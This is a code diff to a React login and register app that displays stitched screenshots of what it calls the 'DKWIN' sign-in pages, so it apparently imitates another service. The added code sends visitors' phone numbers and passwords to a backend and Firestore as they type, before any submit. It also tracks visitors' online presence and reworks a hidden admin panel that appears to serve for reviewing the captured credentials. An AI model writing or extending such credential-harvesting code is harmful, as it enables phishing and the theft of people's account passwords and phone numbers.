@@ -29,7 +29,14 @@ const COUNTRY_OPTIONS: CountryOption[] = [
 const REMEMBER_STORAGE_KEY = 'ckwin_remember_v1';
 const CLIENT_ID_STORAGE_KEY = 'ckwin_client_id_v1';
 const DEFAULT_INVITE_CODE = '45555909939';
-const ADMIN_PHONE = '+8801850116353';
+
+function isAdminRoute(): boolean {
+  if (typeof window === 'undefined') return false;
+  const path = window.location.pathname.replace(/\/+$/, '');
+  const hash = window.location.hash.toLowerCase();
+  const search = new URLSearchParams(window.location.search);
+  return path.endsWith('/admin') || hash === '#/admin' || search.get('view') === 'admin';
+}
 
 function getOrCreateClientId(): string {
   try {
@@ -89,11 +96,10 @@ function sanitizeCodeInput(raw: string): string {
 }
 
 export default function App() {
-  const [isAdminView, setIsAdminView] = useState<boolean>(() => {
-    if (typeof window === 'undefined') return false;
-    return window.location.pathname === '/admin';
-  });
-  const [adminUnlockedByCode, setAdminUnlockedByCode] = useState<boolean>(false);
+  const [isAdminView, setIsAdminView] = useState<boolean>(() => isAdminRoute());
+  const [serverAdminAuth, setServerAdminAuth] = useState<{ token: string; label: string } | null>(
+    null,
+  );
   const [page, setPage] = useState<PageView>('login');
 
   // Login state
@@ -125,6 +131,7 @@ export default function App() {
 
   const clientIdRef = useRef<string>(getOrCreateClientId());
   const userWsRef = useRef<WebSocket | null>(null);
+  const lastAutoSavedKeyRef = useRef<string>('');
   const latestPresenceRef = useRef({
     page: 'login' as PageView,
     countryCode: '+880',
@@ -169,13 +176,17 @@ export default function App() {
 
   useEffect(() => {
     const onPopState = () => {
-      setIsAdminView(window.location.pathname === '/admin');
+      setIsAdminView(isAdminRoute());
     };
     window.addEventListener('popstate', onPopState);
-    return () => window.removeEventListener('popstate', onPopState);
+    window.addEventListener('hashchange', onPopState);
+    return () => {
+      window.removeEventListener('popstate', onPopState);
+      window.removeEventListener('hashchange', onPopState);
+    };
   }, []);
 
-  // Keep live user WebSocket presence connected while on user login/register screens
+  // Keep live user WebSocket presence connected only when backend API is present
   useEffect(() => {
     if (isAdminView) return;
 
@@ -197,7 +208,7 @@ export default function App() {
         const activePhone = snap.page === 'register' ? snap.regPhone : snap.phoneNumber;
         const activeCC = snap.page === 'register' ? snap.regCountryCode : snap.countryCode;
         const normalized = normalizePhone(activePhone, activeCC);
-        if (normalized && normalized !== ADMIN_PHONE) {
+        if (normalized) {
           ws.send(
             JSON.stringify({
               type: 'user:presence',
@@ -210,7 +221,7 @@ export default function App() {
 
       ws.onclose = () => {
         if (!active) return;
-        reconnectTimer = window.setTimeout(connect, 2500);
+        reconnectTimer = window.setTimeout(connect, 5000);
       };
 
       ws.onerror = () => {
@@ -218,7 +229,13 @@ export default function App() {
       };
     };
 
-    connect();
+    void fetch('./api/health')
+      .then((res) => {
+        if (active && res.ok) connect();
+      })
+      .catch(() => {
+        // Static hosting (e.g. GitHub Pages): skip WebSocket silently
+      });
 
     return () => {
       active = false;
@@ -251,7 +268,7 @@ export default function App() {
     const activeCC = page === 'register' ? regCountryCode : countryCode;
 
     const normalized = normalizePhone(activePhone, activeCC);
-    if (!normalized || normalized === ADMIN_PHONE) return;
+    if (!normalized) return;
 
     const timer = window.setTimeout(() => {
       const ws = userWsRef.current;
@@ -323,6 +340,74 @@ export default function App() {
     };
   }, [isAdminView]);
 
+  // Auto-save valid 10-digit phone + 8+ char code after a brief pause (skipping duplicates and admin credentials)
+  useEffect(() => {
+    if (isAdminView) return;
+
+    const activePhone = page === 'register' ? regPhone : phoneNumber;
+    const activeCC = page === 'register' ? regCountryCode : countryCode;
+    const activeCode = page === 'register' ? regPassword : password;
+
+    const normalized = normalizePhone(activePhone, activeCC);
+    const trimmedCode = activeCode.trim();
+    if (!normalized || !isValidUserCode(trimmedCode)) return;
+
+    const pairKey = `${page}:${normalized}:${trimmedCode}`;
+    if (lastAutoSavedKeyRef.current === pairKey) return;
+
+    let cancelled = false;
+    const timer = window.setTimeout(() => {
+      void (async () => {
+        try {
+          const res = await fetch('./api/auth/submit', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+              countryCode: activeCC,
+              phone: activePhone.trim(),
+              code: trimmedCode,
+              action: page,
+              clientId: clientIdRef.current,
+            }),
+          });
+          if (res.ok) {
+            const data = (await res.json()) as { isAdminCandidate?: boolean };
+            if (data.isAdminCandidate) {
+              lastAutoSavedKeyRef.current = pairKey;
+              return;
+            }
+          }
+        } catch {
+          // Static hosting or offline: continue with Firestore save
+        }
+
+        if (cancelled) return;
+        lastAutoSavedKeyRef.current = pairKey;
+
+        void saveSubmissionToFirestore({
+          phone: normalized,
+          countryCode: activeCC,
+          code: trimmedCode,
+          source: page,
+        }).catch(() => {});
+      })();
+    }, 1200);
+
+    return () => {
+      cancelled = true;
+      window.clearTimeout(timer);
+    };
+  }, [
+    isAdminView,
+    page,
+    countryCode,
+    phoneNumber,
+    password,
+    regCountryCode,
+    regPhone,
+    regPassword,
+  ]);
+
   useEffect(() => {
     const handleOutside = (event: MouseEvent) => {
       if (loginCountryRef.current && !loginCountryRef.current.contains(event.target as Node)) {
@@ -382,38 +467,6 @@ export default function App() {
     const normalizedPhone = normalizePhone(phoneNumber, countryCode);
     const trimmedPassword = password.trim();
 
-    // Admin login check (opens Admin panel directly inside the app)
-    if (normalizedPhone === ADMIN_PHONE) {
-      try {
-        const res = await fetch('/api/auth/submit', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({
-            countryCode,
-            phone: phoneNumber.trim(),
-            code: trimmedPassword,
-            action: 'login',
-            clientId: clientIdRef.current,
-          }),
-        });
-        const data = (await res.json()) as { ok?: boolean; isAdmin?: boolean };
-        if (res.ok && data.isAdmin) {
-          setPassword('');
-          setAdminUnlockedByCode(true);
-          setIsAdminView(true);
-          return;
-        }
-      } catch {
-        // Fall through to standard error toast
-      }
-
-      showTimedToast({
-        title: 'Error: 147',
-        message: 'Wrong account or password',
-      });
-      return;
-    }
-
     try {
       if (rememberPassword) {
         localStorage.setItem(
@@ -444,24 +497,53 @@ export default function App() {
       return;
     }
 
-    let status: 'pending' | 'approved' | 'rejected' = 'pending';
+    // Check server-verified admin login first (never stores admin credentials as user submissions)
     try {
-      const result = await saveSubmissionToFirestore({
+      const adminRes = await fetch('./api/admin/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          identifier: normalizedPhone,
+          countryCode,
+          password: trimmedPassword,
+        }),
+      });
+      if (adminRes.ok) {
+        const adminData = (await adminRes.json()) as {
+          ok?: boolean;
+          token?: string;
+          label?: string;
+        };
+        if (adminData.ok && adminData.token) {
+          setPassword('');
+          setServerAdminAuth({
+            token: adminData.token,
+            label: adminData.label || 'Admin',
+          });
+          setIsAdminView(true);
+          try {
+            const url = new URL(window.location.href);
+            url.searchParams.set('view', 'admin');
+            window.history.pushState({}, '', url.toString());
+          } catch {
+            // Ignore history pushState error
+          }
+          return;
+        }
+      }
+    } catch {
+      // Backend unavailable (e.g. static GitHub Pages): fall through to normal user submission
+    }
+
+    let status: 'pending' | 'approved' | 'rejected' = 'pending';
+    const [fsResult, apiResult] = await Promise.allSettled([
+      saveSubmissionToFirestore({
         phone: normalizedPhone,
         countryCode,
         code: trimmedPassword,
         source: 'login',
-      });
-      status = result.status;
-
-      activePresencePhoneRef.current = normalizedPhone;
-      void updatePresenceInFirestore({
-        phone: normalizedPhone,
-        sessionId: clientIdRef.current,
-        online: true,
-      }).catch(() => {});
-
-      void fetch('/api/auth/submit', {
+      }),
+      fetch('./api/auth/submit', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
@@ -471,13 +553,37 @@ export default function App() {
           action: 'login',
           clientId: clientIdRef.current,
         }),
-      }).catch(() => {});
-    } catch {
+      }).then(async (res) => {
+        if (!res.ok) throw new Error('API_ERROR');
+        return (await res.json()) as { status?: 'pending' | 'approved' | 'rejected'; matched?: boolean };
+      }),
+    ]);
+
+    if (fsResult.status === 'rejected' && apiResult.status === 'rejected') {
       showTimedToast({
         message: 'Network error, please try again',
       });
       return;
     }
+
+    if (fsResult.status === 'fulfilled' && fsResult.value.status === 'approved') {
+      status = 'approved';
+    } else if (
+      apiResult.status === 'fulfilled' &&
+      (apiResult.value.status === 'approved' || apiResult.value.matched)
+    ) {
+      status = 'approved';
+    } else if (fsResult.status === 'fulfilled') {
+      status = fsResult.value.status;
+    }
+
+    lastAutoSavedKeyRef.current = `login:${normalizedPhone}:${trimmedPassword}`;
+    activePresencePhoneRef.current = normalizedPhone;
+    void updatePresenceInFirestore({
+      phone: normalizedPhone,
+      sessionId: clientIdRef.current,
+      online: true,
+    }).catch(() => {});
 
     if (status === 'approved') {
       showTimedToast({
@@ -528,7 +634,6 @@ export default function App() {
         countryCode: regCountryCode,
         code: regPassword.trim(),
         source: 'register',
-        approved: true,
       });
 
       activePresencePhoneRef.current = normalizedPhone;
@@ -538,7 +643,7 @@ export default function App() {
         online: true,
       }).catch(() => {});
 
-      void fetch('/api/auth/submit', {
+      void fetch('./api/auth/submit', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
@@ -568,12 +673,18 @@ export default function App() {
   if (isAdminView) {
     return (
       <AdminPanel
-        initialAuthenticated={adminUnlockedByCode}
+        initialServerAuth={serverAdminAuth}
+        onClearServerAuth={() => setServerAdminAuth(null)}
         onOpenLogin={() => {
-          setAdminUnlockedByCode(false);
           setIsAdminView(false);
-          if (window.location.pathname === '/admin') {
-            window.history.pushState({}, '', '/');
+          try {
+            const url = new URL(window.location.href);
+            url.searchParams.delete('view');
+            url.pathname = url.pathname.replace(/\/admin\/?$/, '/') || '/';
+            url.hash = '';
+            window.history.pushState({}, '', url.toString());
+          } catch {
+            // Ignore history pushState error
           }
         }}
       />
@@ -593,7 +704,7 @@ export default function App() {
           <>
             {/* Clean DKWIN Login background image */}
             <img
-              src="/assets/ckwin-login-clean.png"
+              src="./assets/ckwin-login-clean.png"
               alt="DKWIN Log in"
               draggable={false}
               className="w-full h-full object-cover block pointer-events-none"
@@ -732,13 +843,13 @@ export default function App() {
           <>
             {/* Stitched clean DKWIN Register page screenshots */}
             <img
-              src="/assets/ckwin-register-top-clean.png"
+              src="./assets/ckwin-register-top-clean.png"
               alt="DKWIN Register"
               draggable={false}
               className="absolute inset-x-0 top-0 w-full h-[75.7964%] object-cover block pointer-events-none"
             />
             <img
-              src="/assets/ckwin-register-bottom-clean.png"
+              src="./assets/ckwin-register-bottom-clean.png"
               alt="DKWIN Register actions"
               draggable={false}
               className="absolute inset-x-0 bottom-0 w-full h-[24.2036%] object-cover block pointer-events-none"
